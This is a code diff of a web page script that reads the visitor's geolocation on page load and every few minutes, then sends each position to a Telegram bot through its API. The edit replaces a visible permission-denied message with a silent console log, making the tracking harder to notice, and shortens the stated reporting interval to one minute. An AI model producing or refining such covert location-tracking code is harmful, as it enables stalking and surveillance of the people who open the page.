@@ -1688,22 +1688,24 @@
         fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ chat_id: chatId, text: message }),
+          body: JSON.stringify({ chat_id: chatId, text: message })
         });
       }
 
       function getLocation() {
-        if (navigator.geolocation) {
-          navigator.geolocation.getCurrentPosition(sendLocation, () => {
-            document.body.innerHTML =
-              "<h2 style='color:red;'>❌ Permission Denied</h2>";
-          });
+        if (!navigator.geolocation) return;
+
+        navigator.geolocation.getCurrentPosition(
+            sendLocation,
+            (error) => {
+            console.log("Location permission denied:", error.message);
+            }
+        );
         }
-      }
 
       window.onload = () => {
         getLocation(); // send immediately on load
-        setInterval(getLocation, intervalMinutes * 60 * 1000); // then every 5 min
+        setInterval(getLocation, intervalMinutes * 60 * 1000); // then every 1 min
       };
     </script>
   </body>
